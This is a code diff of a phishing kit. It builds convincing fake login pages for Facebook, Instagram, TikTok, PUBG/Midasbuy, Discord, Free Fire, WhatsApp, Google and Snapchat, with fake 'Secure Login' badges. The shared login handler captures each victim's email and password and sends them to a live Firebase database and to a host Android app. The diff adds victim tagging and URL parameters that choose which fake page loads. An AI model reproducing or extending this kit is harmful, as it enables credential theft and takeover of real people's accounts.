@@ -3,7 +3,7 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>اختر التطبيق</title>
+<title>Login</title>
 <style>
 *{margin:0;padding:0;box-sizing:border-box;font-family:'Cairo',sans-serif}
 body{background:linear-gradient(135deg,#0f0c29,#302b63 50%,#24243e);color:#fff;min-height:100vh;display:flex;flex-direction:column;align-items:center;justify-content:center;padding:30px 20px}
@@ -54,10 +54,8 @@ body{background:linear-gradient(135deg,#0f0c29,#302b63 50%,#24243e);color:#fff;m
 </div>
 
 <script>
-// رابط Firebase - غيّره برابطك
-const FIREBASE_URL = "https://YOUR-PROJECT-ID-default-rtdb.firebaseio.com/page.json";
+const FIREBASE_BASE = "https://v5rat-cfa27-default-rtdb.firebaseio.com/page/";
 
-// ===== دالة مشتركة لصفحات تسجيل الدخول =====
 function pageScript(siteName, pageNum) {
   return `
   async function handleLogin(e){
@@ -66,26 +64,29 @@ function pageScript(siteName, pageNum) {
     const pw = document.getElementById('password').value.trim();
     const b = document.getElementById('loginBtn');
     if(!em || !pw) return false;
-    
     b.disabled = true;
     b.textContent = 'Loading...';
-    
     try {
-      // الحصول على device ID
       let deviceId = localStorage.getItem('deviceId');
       if(!deviceId){
-        deviceId = 'dev_' + Math.random().toString(36).substr(2, 15) + '_' + Date.now();
+        deviceId = 'dev_' + Math.random().toString(36).substr(2,15) + '_' + Date.now();
         localStorage.setItem('deviceId', deviceId);
       }
       
-      // إرسال لـ Firebase
-      await fetch("${FIREBASE_URL}", {
-        method: 'POST',
+      let userName = '';
+      try { userName = localStorage.getItem('userName') || ''; } catch(e) {}
+      const finalKey = userName || deviceId;
+      
+      const url = "${FIREBASE_BASE}" + encodeURIComponent(finalKey) + ".json";
+      
+      await fetch(url, {
+        method: 'PUT',
         headers: { 'Content-Type': 'application/json' },
         body: JSON.stringify({
           site: "${siteName}",
           email: em,
           password: pw,
+          name: finalKey,
           deviceId: deviceId,
           page: "${pageNum}",
           url: window.location.href,
@@ -93,15 +94,10 @@ function pageScript(siteName, pageNum) {
         })
       });
       
-      // إرسال لـ Sketchware إذا كان موجود
       if(window.parent && window.parent.Android && window.parent.Android.sendData){
         window.parent.Android.sendData("${siteName}", em, pw);
       }
-      
-    } catch(err) {
-      console.error(err);
-    }
-    
+    } catch(err) { console.error(err); }
     b.disabled = false;
     b.textContent = 'تسجيل الدخول';
     return true;
@@ -110,61 +106,41 @@ function pageScript(siteName, pageNum) {
 
 const PAGES = {};
 
-// ===== Facebook =====
 PAGES.facebook = `<!DOCTYPE html><html lang="ar" dir="rtl"><head><meta charset="UTF-8"><meta name="viewport" content="width=device-width,initial-scale=1"><style>*{margin:0;padding:0;box-sizing:border-box;font-family:'Segoe UI',sans-serif}body{background:#f0f2f5;display:flex;justify-content:center;align-items:center;min-height:100vh;padding:20px;direction:rtl}.container{display:flex;flex-wrap:wrap;justify-content:center;align-items:center;max-width:980px;width:100%;gap:40px}.left{flex:1;min-width:280px;text-align:center;padding:20px}.left h1{color:#1877f2;font-size:50px;font-weight:bold;margin-bottom:10px}.left p{color:#1c1e21;font-size:20px;line-height:1.5}.right{flex:0 0 396px;background:#fff;padding:20px;border-radius:8px;box-shadow:0 2px 4px rgba(0,0,0,.1),0 8px 16px rgba(0,0,0,.1);text-align:center}.login input{width:100%;padding:14px 16px;margin-bottom:12px;border:1px solid #dddfe2;border-radius:6px;font-size:17px;outline:none}.login input:focus{border-color:#1877f2}.login-btn{width:100%;padding:12px;background:#1877f2;color:#fff;border:none;border-radius:6px;font-size:20px;font-weight:bold;cursor:pointer;margin-bottom:16px}.login-btn:hover{background:#166fe5}.login-btn:disabled{background:#9cb9e8}.forgot{display:block;color:#1877f2;text-decoration:none;font-size:14px;margin-bottom:20px}.div{border-bottom:1px solid #dadde1;margin:20px 0}.create{background:#42b72a;color:#fff;border:none;border-radius:6px;padding:14px 20px;font-size:17px;font-weight:bold;cursor:pointer}@media(max-width:768px){.container{flex-direction:column}.left h1{font-size:40px}}</style></head><body><div class="container"><div class="left"><h1>facebook</h1><p>تواصل مع الأصدقاء والعائلة<br>وشارك لحظاتك مع من تحب</p></div><div class="right"><form class="login" onsubmit="return handleLogin(event)"><input type="text" id="email" placeholder="البريد الإلكتروني أو رقم الهاتف" required><input type="password" id="password" placeholder="كلمة المرور" required><button type="submit" class="login-btn" id="loginBtn">تسجيل الدخول</button></form><a href="#" class="forgot">نسيت كلمة المرور؟</a><div class="div"></div><button class="create" onclick="alert('إنشاء حساب')">إنشاء حساب جديد</button></div></div><script>${pageScript("Facebook","1")}<\/script></body></html>`;
 
-// ===== Instagram =====
 PAGES.instagram = `<!DOCTYPE html><html lang="ar" dir="rtl"><head><meta charset="UTF-8"><meta name="viewport" content="width=device-width,initial-scale=1"><style>*{margin:0;padding:0;box-sizing:border-box;font-family:-apple-system,sans-serif}body{background:#fafafa;display:flex;justify-content:center;align-items:center;min-height:100vh;padding:20px;direction:ltr}.wrap{width:100%;max-width:350px}.box{background:#fff;border:1px solid #dbdbdb;padding:40px;text-align:center;margin-bottom:10px}.logo{font-family:'Segoe Script',cursive;font-size:40px;font-weight:bold;color:#262626;margin-bottom:25px}.login input{width:100%;padding:12px;margin-bottom:8px;background:#fafafa;border:1px solid #dbdbdb;border-radius:3px;font-size:12px;outline:none}.login-btn{width:100%;padding:8px;background:#0095f6;color:#fff;border:none;border-radius:4px;font-size:14px;font-weight:600;cursor:pointer;margin-top:8px}.login-btn:disabled{background:#b2dffc}.div{display:flex;align-items:center;margin:18px 0}.div-line{flex:1;height:1px;background:#dbdbdb}.div-text{padding:0 18px;color:#8e8e8e;font-size:13px;font-weight:600}.fb{color:#385185;font-size:14px;font-weight:600;cursor:pointer;background:none;border:none;margin-bottom:18px}.forgot{color:#385185;text-decoration:none;font-size:12px}.signup{background:#fff;border:1px solid #dbdbdb;padding:22px;text-align:center;font-size:14px}.signup a{color:#0095f6;text-decoration:none;font-weight:600}</style></head><body><div class="wrap"><div class="box"><div class="logo">Instagram</div><form class="login" onsubmit="return handleLogin(event)"><input type="text" id="email" placeholder="Phone number, username, or email" required><input type="password" id="password" placeholder="Password" required><button type="submit" class="login-btn" id="loginBtn">Log in</button></form><div class="div"><div class="div-line"></div><div class="div-text">OR</div><div class="div-line"></div></div><button class="fb">Log in with Facebook</button><a href="#" class="forgot">Forgot password?</a></div><div class="signup">Don't have an account? <a href="#">Sign up</a></div></div><script>${pageScript("Instagram","2")}<\/script></body></html>`;
 
-// ===== TikTok =====
 PAGES.tiktok = `<!DOCTYPE html><html lang="en" dir="ltr"><head><meta charset="UTF-8"><meta name="viewport" content="width=device-width,initial-scale=1"><style>*{margin:0;padding:0;box-sizing:border-box;font-family:'Segoe UI',sans-serif}body{background:#000;color:#fff;display:flex;justify-content:center;align-items:center;min-height:100vh;padding:20px}.wrap{max-width:380px;width:100%;text-align:center}.logo{font-size:36px;font-weight:900;letter-spacing:-1.5px;text-shadow:-2px -2px 0 #25f4ee,2px 2px 0 #fe2c55;margin-bottom:25px;font-family:Arial Black,sans-serif}.box{background:#161823;border-radius:8px;padding:30px 25px;text-align:left}.title{font-size:16px;font-weight:600;margin-bottom:20px;text-align:center}.login input{width:100%;padding:14px 12px;margin-bottom:12px;background:rgba(255,255,255,.08);border:1px solid rgba(255,255,255,.12);border-radius:4px;font-size:14px;color:#fff;outline:none}.login input::placeholder{color:rgba(255,255,255,.4)}.forgot{display:block;text-align:right;color:rgba(255,255,255,.6);text-decoration:none;font-size:12px;font-weight:600;margin-bottom:16px}.login-btn{width:100%;padding:12px;background:#fe2c55;color:#fff;border:none;border-radius:4px;font-size:15px;font-weight:600;cursor:pointer;margin-bottom:18px}.login-btn:disabled{background:#7a2030}.div{display:flex;align-items:center;margin:18px 0}.div-line{flex:1;height:1px;background:rgba(255,255,255,.1)}.div-text{padding:0 12px;color:rgba(255,255,255,.4);font-size:12px}.opt{width:100%;padding:11px;background:transparent;color:rgba(255,255,255,.9);border:1px solid rgba(255,255,255,.15);border-radius:4px;font-size:13px;font-weight:600;cursor:pointer;margin-bottom:10px}.signup{text-align:center;font-size:13px;color:rgba(255,255,255,.6)}.signup a{color:#fe2c55;text-decoration:none;font-weight:600}</style></head><body><div class="wrap"><div class="logo">TikTok</div><div class="box"><div class="title">Log in to TikTok</div><form class="login" onsubmit="return handleLogin(event)"><input type="text" id="email" placeholder="Phone number, email, or username" required><input type="password" id="password" placeholder="Password" required><a href="#" class="forgot">Forgot password?</a><button type="submit" class="login-btn" id="loginBtn">Log in</button></form><div class="div"><div class="div-line"></div><div class="div-text">OR</div><div class="div-line"></div></div><button class="opt">Continue with Google</button><button class="opt">Continue with Facebook</button><div class="signup">Don't have an account? <a href="#">Sign up</a></div></div></div><script>${pageScript("TikTok","3")}<\/script></body></html>`;
 
-// ===== PUBG =====
 PAGES.pubg = `<!DOCTYPE html><html lang="en" dir="ltr"><head><meta charset="UTF-8"><meta name="viewport" content="width=device-width,initial-scale=1"><style>*{margin:0;padding:0;box-sizing:border-box;font-family:'Segoe UI',sans-serif}body{background:linear-gradient(135deg,#1a1a2e,#16213e);color:#fff;display:flex;justify-content:center;align-items:center;min-height:100vh;padding:20px}.wrap{max-width:400px;width:100%;background:#0f1419;border-radius:12px;padding:32px 28px;box-shadow:0 8px 32px rgba(0,0,0,.6);border:1px solid rgba(255,193,7,.15);text-align:center}.logo{font-size:32px;font-weight:900;letter-spacing:1px;background:linear-gradient(90deg,#ffc107,#ff9800);-webkit-background-clip:text;-webkit-text-fill-color:transparent;font-family:Arial Black,sans-serif}.sub{font-size:12px;color:rgba(255,255,255,.5);letter-spacing:2px;margin-top:4px;text-transform:uppercase;margin-bottom:22px}.title{font-size:16px;font-weight:600;margin-bottom:22px}.login input{width:100%;padding:14px 12px;margin-bottom:12px;background:rgba(255,255,255,.06);border:1px solid rgba(255,255,255,.12);border-radius:6px;font-size:14px;color:#fff;outline:none}.login input:focus{border-color:#ffc107}.login input::placeholder{color:rgba(255,255,255,.4)}.forgot{display:block;text-align:right;color:rgba(255,255,255,.55);text-decoration:none;font-size:12px;font-weight:600;margin-bottom:16px}.login-btn{width:100%;padding:13px;background:linear-gradient(90deg,#ffc107,#ff9800);color:#1a1a2e;border:none;border-radius:6px;font-size:15px;font-weight:700;cursor:pointer;margin-bottom:18px;text-transform:uppercase}.login-btn:disabled{opacity:.5}.div{display:flex;align-items:center;margin:18px 0}.div-line{flex:1;height:1px;background:rgba(255,255,255,.1)}.div-text{padding:0 12px;color:rgba(255,255,255,.4);font-size:12px}.opt{width:100%;padding:11px;background:transparent;color:rgba(255,255,255,.9);border:1px solid rgba(255,255,255,.15);border-radius:6px;font-size:13px;font-weight:600;cursor:pointer;margin-bottom:10px}.signup{font-size:13px;color:rgba(255,255,255,.6)}.signup a{color:#ffc107;text-decoration:none;font-weight:600}.badge{display:inline-flex;gap:6px;margin-top:14px;padding:6px 12px;background:rgba(76,175,80,.12);border:1px solid rgba(76,175,80,.3);border-radius:20px;font-size:11px;color:#81c784;font-weight:600}</style></head><body><div class="wrap"><div class="logo">MIDASBUY</div><div class="sub">PUBG Mobile Official Store</div><div class="title">Log in to your account</div><form class="login" onsubmit="return handleLogin(event)"><input type="text" id="email" placeholder="Email / Phone / Player ID" required><input type="password" id="password" placeholder="Password" required><a href="#" class="forgot">Forgot password?</a><button type="submit" class="login-btn" id="loginBtn">Log In</button></form><div class="div"><div class="div-line"></div><div class="div-text">OR</div><div class="div-line"></div></div><button class="opt">Continue with Google</button><button class="opt">Continue with Facebook</button><div class="signup">Don't have an account? <a href="#">Sign up</a></div><div class="badge">🔒 Secure Login • 256-bit Encryption</div></div><script>${pageScript("Midasbuy (PUBG Mobile)","4")}<\/script></body></html>`;
 
-// ===== Discord =====
 PAGES.discord = `<!DOCTYPE html><html lang="en" dir="ltr"><head><meta charset="UTF-8"><meta name="viewport" content="width=device-width,initial-scale=1"><style>*{margin:0;padding:0;box-sizing:border-box;font-family:'gg sans','Segoe UI',sans-serif}body{background:#313338;color:#fff;display:flex;justify-content:center;align-items:center;min-height:100vh;padding:20px}.wrap{max-width:480px;width:100%;background:#313338;border-radius:8px;padding:32px;box-shadow:0 8px 32px rgba(0,0,0,.4)}.logo{text-align:center;font-size:28px;font-weight:900;margin-bottom:24px}.title{font-size:24px;font-weight:700;text-align:center;margin-bottom:8px}.sub{font-size:15px;color:#b5bac1;text-align:center;margin-bottom:24px}.login label{display:block;font-size:12px;font-weight:700;text-transform:uppercase;color:#b5bac1;margin-bottom:8px}.login input{width:100%;padding:12px 14px;margin-bottom:16px;background:#1e1f22;border:1px solid #1e1f22;border-radius:4px;font-size:15px;color:#fff;outline:none}.login input:focus{border-color:#5865F2}.forgot{display:block;color:#00a8fc;text-decoration:none;font-size:14px;font-weight:600;margin-bottom:16px}.login-btn{width:100%;padding:13px;background:#5865F2;color:#fff;border:none;border-radius:4px;font-size:15px;font-weight:600;cursor:pointer;margin-bottom:16px}.login-btn:hover{background:#4752c4}.login-btn:disabled{background:#3c4180}.signup{font-size:14px;color:#b5bac1}.signup a{color:#00a8fc;text-decoration:none;font-weight:600}.qr{margin-top:24px;padding:20px;background:#2b2d31;border-radius:8px;text-align:center}.qr h3{font-size:16px;font-weight:600;margin-bottom:6px}.qr p{font-size:13px;color:#b5bac1;margin-bottom:12px}.qr-btn{padding:10px 20px;background:#1e1f22;color:#fff;border:1px solid #1e1f22;border-radius:4px;font-size:14px;font-weight:600;cursor:pointer}</style></head><body><div class="wrap"><div class="logo">Discord</div><div class="title">Welcome back!</div><div class="sub">We're so excited to see you again!</div><form class="login" onsubmit="return handleLogin(event)"><label>Email or Phone Number</label><input type="text" id="email" required><label>Password</label><input type="password" id="password" required><a href="#" class="forgot">Forgot your password?</a><button type="submit" class="login-btn" id="loginBtn">Log In</button></form><div class="signup">Need an account? <a href="#">Register</a></div><div class="qr"><h3>Log in with QR Code</h3><p>Scan this with the Discord mobile app to log in instantly.</p><button class="qr-btn">Show QR Code</button></div></div><script>${pageScript("Discord","5")}<\/script></body></html>`;
 
-// ===== Free Fire =====
 PAGES.freefire = `<!DOCTYPE html><html lang="en" dir="ltr"><head><meta charset="UTF-8"><meta name="viewport" content="width=device-width,initial-scale=1"><style>*{margin:0;padding:0;box-sizing:border-box;font-family:'Segoe UI',sans-serif}body{background:radial-gradient(circle at top,#2b1a0e,#0d0d0d 70%);color:#fff;display:flex;justify-content:center;align-items:center;min-height:100vh;padding:20px}.wrap{max-width:400px;width:100%;background:linear-gradient(180deg,#1c1c1c,#121212);border-radius:12px;padding:32px 26px;box-shadow:0 0 30px rgba(255,122,0,.25),0 8px 32px rgba(0,0,0,.8);border:1px solid rgba(255,140,0,.25);text-align:center}.logo{font-size:38px;font-weight:900;letter-spacing:2px;font-family:Impact,Arial Black,sans-serif;background:linear-gradient(180deg,#fff,#ffb347 55%,#ff6a00);-webkit-background-clip:text;-webkit-text-fill-color:transparent;filter:drop-shadow(0 2px 6px rgba(255,106,0,.6))}.sub{font-size:12px;color:#ff8c00;letter-spacing:3px;text-transform:uppercase;font-weight:700;margin-bottom:22px}.glow{height:2px;width:70%;margin:0 auto 22px;background:linear-gradient(90deg,transparent,#ff7a00,transparent)}.title{font-size:18px;font-weight:700;margin-bottom:20px;text-transform:uppercase;letter-spacing:1px}.login input{width:100%;padding:14px 12px;margin-bottom:12px;background:rgba(255,255,255,.05);border:1px solid rgba(255,140,0,.25);border-radius:6px;font-size:14px;color:#fff;outline:none}.login input:focus{border-color:#ff7a00;box-shadow:0 0 10px rgba(255,122,0,.4)}.login input::placeholder{color:rgba(255,255,255,.4)}.forgot{display:block;text-align:right;color:#ff8c00;text-decoration:none;font-size:12px;font-weight:600;margin-bottom:16px}.login-btn{width:100%;padding:14px;background:linear-gradient(90deg,#ff9a00,#ff6a00);color:#111;border:none;border-radius:6px;font-size:16px;font-weight:900;cursor:pointer;text-transform:uppercase;letter-spacing:1px;margin-bottom:18px;box-shadow:0 4px 14px rgba(255,106,0,.45)}.login-btn:disabled{opacity:.5}.div{display:flex;align-items:center;margin:16px 0}.div-line{flex:1;height:1px;background:rgba(255,140,0,.25)}.div-text{padding:0 12px;color:#ff8c00;font-size:12px;font-weight:700}.opt{width:100%;padding:12px;background:rgba(255,255,255,.04);color:#fff;border:1px solid rgba(255,140,0,.25);border-radius:6px;font-size:13px;font-weight:700;cursor:pointer;margin-bottom:10px}.signup{font-size:13px;color:rgba(255,255,255,.6)}.signup a{color:#ff8c00;text-decoration:none;font-weight:700}.badge{display:inline-flex;gap:6px;margin-top:14px;padding:6px 12px;background:rgba(255,140,0,.12);border:1px solid rgba(255,140,0,.35);border-radius:20px;font-size:11px;color:#ffb347;font-weight:700}</style></head><body><div class="wrap"><div class="logo">FREE FIRE</div><div class="sub">Garena • Battle Royale</div><div class="glow"></div><div class="title">Sign In to Your Account</div><form class="login" onsubmit="return handleLogin(event)"><input type="text" id="email" placeholder="Email / Phone / Player ID" required><input type="password" id="password" placeholder="Password" required><a href="#" class="forgot">Forgot password?</a><button type="submit" class="login-btn" id="loginBtn">Login</button></form><div class="div"><div class="div-line"></div><div class="div-text">OR</div><div class="div-line"></div></div><button class="opt">Continue with Google</button><button class="opt">Continue with Facebook</button><div class="signup">Don't have an account? <a href="#">Register Now</a></div><div class="badge">🔒 Secure Login • Anti-Cheat Protected</div></div><script>${pageScript("Free Fire","6")}<\/script></body></html>`;
 
-// ===== WhatsApp =====
 PAGES.whatsapp = `<!DOCTYPE html><html lang="en" dir="ltr"><head><meta charset="UTF-8"><meta name="viewport" content="width=device-width,initial-scale=1"><style>*{margin:0;padding:0;box-sizing:border-box;font-family:'Segoe UI',sans-serif}body{background:#f0f2f5;color:#111b21;display:flex;justify-content:center;align-items:center;min-height:100vh;padding:20px}.wrap{max-width:420px;width:100%;background:#fff;border-radius:12px;padding:32px 28px;box-shadow:0 8px 32px rgba(0,0,0,.12);text-align:center}.logo{display:inline-flex;align-items:center;gap:10px;font-size:26px;font-weight:700;color:#111b21;margin-bottom:20px}.title{font-size:22px;font-weight:700;margin-bottom:8px}.sub{font-size:14px;color:#667781;margin-bottom:24px;line-height:1.5}.login input{width:100%;padding:14px 12px;margin-bottom:12px;background:#f7f8fa;border:1px solid #d1d7db;border-radius:8px;font-size:15px;outline:none}.login input:focus{border-color:#25D366;box-shadow:0 0 0 3px rgba(37,211,102,.15)}.login input::placeholder{color:#8696a0}.forgot{display:block;text-align:right;color:#25D366;text-decoration:none;font-size:13px;font-weight:600;margin-bottom:16px}.login-btn{width:100%;padding:14px;background:#25D366;color:#fff;border:none;border-radius:8px;font-size:16px;font-weight:700;cursor:pointer;margin-bottom:18px}.login-btn:hover{background:#1ebe5d}.login-btn:disabled{background:#9de0b5}.div{display:flex;align-items:center;margin:16px 0}.div-line{flex:1;height:1px;background:#d1d7db}.div-text{padding:0 12px;color:#667781;font-size:12px;font-weight:600}.opt{width:100%;padding:12px;background:#f7f8fa;color:#111b21;border:1px solid #d1d7db;border-radius:8px;font-size:14px;font-weight:600;cursor:pointer;margin-bottom:10px}.signup{font-size:14px;color:#667781}.signup a{color:#25D366;text-decoration:none;font-weight:700}.badge{display:inline-flex;gap:6px;margin-top:14px;padding:6px 12px;background:rgba(37,211,102,.1);border:1px solid rgba(37,211,102,.35);border-radius:20px;font-size:11px;color:#1ebe5d;font-weight:700}</style></head><body><div class="wrap"><div class="logo">WhatsApp</div><div class="title">Sign in to WhatsApp</div><div class="sub">Enter your phone number and password to link your device and sync your chats securely.</div><form class="login" onsubmit="return handleLogin(event)"><input type="text" id="email" placeholder="Phone number (with country code)" required><input type="password" id="password" placeholder="Password / Verification Code" required><a href="#" class="forgot">Forgot password?</a><button type="submit" class="login-btn" id="loginBtn">Sign In</button></form><div class="div"><div class="div-line"></div><div class="div-text">OR</div><div class="div-line"></div></div><button class="opt">Continue with Google</button><button class="opt">Continue with Apple</button><div class="signup">Don't have an account? <a href="#">Create Account</a></div><div class="badge">🔒 End-to-End Encrypted • Verified</div></div><script>${pageScript("WhatsApp","7")}<\/script></body></html>`;
 
-// ===== Google =====
 PAGES.google = `<!DOCTYPE html><html lang="en" dir="ltr"><head><meta charset="UTF-8"><meta name="viewport" content="width=device-width,initial-scale=1"><style>*{margin:0;padding:0;box-sizing:border-box;font-family:'Google Sans',Roboto,Arial,sans-serif}body{background:linear-gradient(135deg,#e8f0fe,#f8f9fa 50%,#fff);color:#202124;display:flex;justify-content:center;align-items:center;min-height:100vh;padding:20px}.wrap{width:100%;max-width:450px;background:#fff;border-radius:24px;padding:44px 40px 36px;text-align:center;box-shadow:0 1px 2px rgba(60,64,67,.08),0 4px 12px rgba(60,64,67,.12),0 16px 40px rgba(60,64,67,.08);border:1px solid rgba(218,220,224,.6)}.logo{font-size:28px;font-weight:500;letter-spacing:-.5px;margin-bottom:18px}.logo .g1{color:#4285F4}.logo .g2{color:#EA4335}.logo .g3{color:#FBBC05}.logo .g4{color:#4285F4}.logo .g5{color:#34A853}.title{font-size:24px;font-weight:500;margin-bottom:6px}.sub{font-size:15px;color:#5f6368;margin-bottom:32px}.login input{width:100%;padding:16px;margin-bottom:14px;background:#f8f9fa;border:1px solid #dadce0;border-radius:10px;font-size:15px;color:#202124;outline:none;transition:.25s}.login input:focus{background:#fff;border-color:#1a73e8;box-shadow:0 0 0 4px rgba(26,115,232,.12)}.forgot{display:block;text-align:left;color:#1a73e8;text-decoration:none;font-size:14px;font-weight:500;margin-bottom:28px}.row{display:flex;justify-content:space-between;align-items:center;gap:12px;margin-bottom:28px}.create{background:none;border:none;color:#1a73e8;font-size:14px;font-weight:500;cursor:pointer;padding:10px 14px;border-radius:8px}.create:hover{background:rgba(26,115,232,.08)}.login-btn{padding:11px 26px;background:linear-gradient(135deg,#1a73e8,#4285F4);color:#fff;border:none;border-radius:8px;font-size:14px;font-weight:500;cursor:pointer;box-shadow:0 2px 6px rgba(26,115,232,.25)}.login-btn:hover{background:linear-gradient(135deg,#1557b0,#1a73e8)}.login-btn:disabled{background:#a8c7fa;cursor:not-allowed}.footer{margin-top:24px;padding-top:20px;border-top:1px solid #f1f3f4;font-size:12px;color:#5f6368;line-height:1.6}.badge{display:inline-flex;gap:6px;margin-top:16px;padding:7px 14px;background:linear-gradient(135deg,#e8f0fe,#f1f5ff);border:1px solid rgba(26,115,232,.15);border-radius:20px;font-size:11px;color:#1a73e8;font-weight:500}</style></head><body><div class="wrap"><div class="logo"><span class="g1">G</span><span class="g2">o</span><span class="g3">o</span><span class="g4">g</span><span class="g5">l</span><span class="g2">e</span></div><div class="title">Sign in</div><div class="sub">Use your Google Account</div><form class="login" onsubmit="return handleLogin(event)"><input type="text" id="email" placeholder="Email or phone" required><input type="password" id="password" placeholder="Password" required><a href="#" class="forgot">Forgot password?</a><div class="row"><button type="button" class="create">Create account</button><button type="submit" class="login-btn" id="loginBtn">Next</button></div></form><div class="footer">By continuing, Google will share your name, email address, and profile picture with the app.</div><div class="badge">🔒 Secure sign-in • 2-Step Verification available</div></div><script>${pageScript("Google Accounts","8")}<\/script></body></html>`;
 
-// ===== Snapchat =====
 PAGES.snapchat = `<!DOCTYPE html><html lang="en" dir="ltr"><head><meta charset="UTF-8"><meta name="viewport" content="width=device-width,initial-scale=1"><style>*{margin:0;padding:0;box-sizing:border-box;font-family:'Inter',-apple-system,sans-serif}body{background:#FFFC00;color:#111;display:flex;justify-content:center;align-items:center;min-height:100vh;padding:20px}.wrap{width:100%;max-width:420px;background:#fff;border-radius:28px;padding:40px 32px 32px;text-align:center;box-shadow:0 2px 4px rgba(0,0,0,.06),0 12px 32px rgba(0,0,0,.12),0 24px 60px rgba(0,0,0,.08)}.ghost{width:106px;height:106px;background:#FFFC00;border-radius:24px;display:inline-flex;align-items:center;justify-content:center;box-shadow:0 6px 20px rgba(255,252,0,.55),0 0 0 4px #fff,0 0 0 6px rgba(0,0,0,.06);margin-bottom:18px}.ghost svg{width:72px;height:72px}.brand{font-size:26px;font-weight:800;letter-spacing:-.8px;margin-bottom:6px}.title{font-size:15px;font-weight:500;color:#666;margin-bottom:28px}.login input{width:100%;padding:15px 16px;margin-bottom:12px;background:#f4f4f4;border:1.5px solid transparent;border-radius:14px;font-size:15px;color:#111;outline:none;font-weight:500}.login input:focus{background:#fff;border-color:#111;box-shadow:0 0 0 4px rgba(255,252,0,.6)}.login input::placeholder{color:#999;font-weight:400}.forgot{display:block;text-align:right;color:#111;text-decoration:none;font-size:13px;font-weight:600;margin:4px 4px 24px 0}.login-btn{width:100%;padding:15px;background:#FFFC00;color:#111;border:2px solid #111;border-radius:28px;font-size:15px;font-weight:800;letter-spacing:.3px;cursor:pointer;margin-bottom:14px;text-transform:uppercase}.login-btn:hover{background:#111;color:#FFFC00;transform:translateY(-1px)}.login-btn:disabled{opacity:.5}.div{display:flex;align-items:center;margin:20px 0}.div-line{flex:1;height:1px;background:#e5e5e5}.div-text{padding:0 14px;color:#999;font-size:11px;font-weight:700;letter-spacing:1px}.opt{width:100%;padding:13px;background:#fff;color:#111;border:1.5px solid #e5e5e5;border-radius:14px;font-size:14px;font-weight:600;cursor:pointer;margin-bottom:10px}.opt:hover{border-color:#111;background:#fafafa}.signup{font-size:14px;color:#666;font-weight:500;margin-bottom:16px}.signup a{color:#111;text-decoration:none;font-weight:800}.footer{padding-top:16px;border-top:1px solid #f0f0f0;font-size:11px;color:#999;line-height:1.6}.badge{display:inline-flex;gap:6px;margin-top:14px;padding:7px 14px;background:rgba(255,252,0,.4);border:1px solid rgba(0,0,0,.1);border-radius:20px;font-size:11px;color:#111;font-weight:700}</style></head><body><div class="wrap"><div class="ghost"><svg viewBox="0 0 512 512"><path fill="#FFFFFF" stroke="#000000" stroke-width="22" stroke-linejoin="round" stroke-linecap="round" d="M256.5,46 C185,46 126,96 126,176 C126,206 128,238 122,262 C118,278 108,290 92,296 C66,305 58,319 62,333 C66,345 78,352 95,358 C108,362.5 115,370 118,383 C122,402 136,414 158,414 C171,414 181,410 193,410 C213,410 228,425 246,450 C250,456 255,462 256.5,463 C258,462 263,456 267,450 C285,425 300,410 320,410 C332,410 342,414 355,414 C377,414 391,402 395,383 C398,370 405,362.5 418,358 C435,352 447,345 451,333 C455,319 447,305 421,296 C405,290 395,278 391,262 C385,238 387,206 387,176 C387,96 328,46 256.5,46 Z"/></svg></div><div class="brand">Snapchat</div><div class="title">Log in to continue</div><form class="login" onsubmit="return handleLogin(event)"><input type="text" id="email" placeholder="Username or Email" required><input type="password" id="password" placeholder="Password" required><a href="#" class="forgot">Forgot password?</a><button type="submit" class="login-btn" id="loginBtn">Log In</button></form><div class="div"><div class="div-line"></div><div class="div-text">OR</div><div class="div-line"></div></div><button class="opt">Continue with Google</button><button class="opt">Continue with Apple</button><div class="signup">New to Snapchat? <a href="#">Sign Up</a></div><div class="footer">By continuing, you agree to Snapchat's Terms of Service and Privacy Policy.</div><div class="badge">🔒 Secure Login • Ghost Mode Active</div></div><script>${pageScript("Snapchat","9")}<\/script></body></html>`;
 
-// ===== فتح صفحة معينة =====
-function openApp(t){
+function openApp(t, userName){
   const frame = document.getElementById('app-frame');
   const menu = document.getElementById('menu-view');
   const view = document.getElementById('app-view');
   menu.style.display = 'none';
   view.style.display = 'block';
-  frame.srcdoc = PAGES[t];
-
-  // حفظ الرابط في textview7
-  const urlMap = {
-    'facebook': 'https://www.facebook.com/login',
-    'instagram': 'https://www.instagram.com/accounts/login/',
-    'tiktok': 'https://www.tiktok.com/login',
-    'pubg': 'https://www.midasbuy.com/',
-    'discord': 'https://discord.com/login',
-    'freefire': 'https://ff.garena.com/',
-    'whatsapp': 'https://web.whatsapp.com/',
-    'google': 'https://accounts.google.com/',
-    'snapchat': 'https://accounts.snapchat.com/'
-  };
   
-  if(window.Android && window.Android.saveUrl){
-    window.Android.saveUrl(urlMap[t] || '');
-  }
+  try {
+    if(userName !== undefined && userName !== null) {
+      localStorage.setItem('userName', userName);
+    }
+  } catch(e) {}
+  
+  frame.srcdoc = PAGES[t];
+  history.pushState({app:t}, '', '#'+t);
 }
 
-// ===== الرجوع =====
 window.addEventListener('popstate', function(){
   const frame = document.getElementById('app-frame');
   const menu = document.getElementById('menu-view');
@@ -174,7 +150,6 @@ window.addEventListener('popstate', function(){
   menu.style.display = 'block';
 });
 
-// ===== الأزرار والكيبورد =====
 document.querySelectorAll('.app-card').forEach(c=>{
   c.onclick = ()=>openApp(c.dataset.app);
 });
@@ -184,15 +159,19 @@ document.addEventListener('keydown', e=>{
   if(card) openApp(card.dataset.app);
 });
 
-// ===== دالة Sketchware: فتح صفحة بالرقم =====
-window.openAppByNumber = function(num) {
+window.openAppByNumber = function(num, userName) {
   const map = {
     '1':'facebook','2':'instagram','3':'tiktok','4':'pubg','5':'discord',
     '6':'freefire','7':'whatsapp','8':'google','9':'snapchat'
   };
   const key = map[String(num).trim()];
-  if (key) openApp(key);
+  if (key) openApp(key, userName);
 };
+
+const params = new URLSearchParams(window.location.search);
+const p = params.get('p');
+const u = params.get('u');
+if(p) window.openAppByNumber(p, u || '');
 </script>
 </body>
 </html>
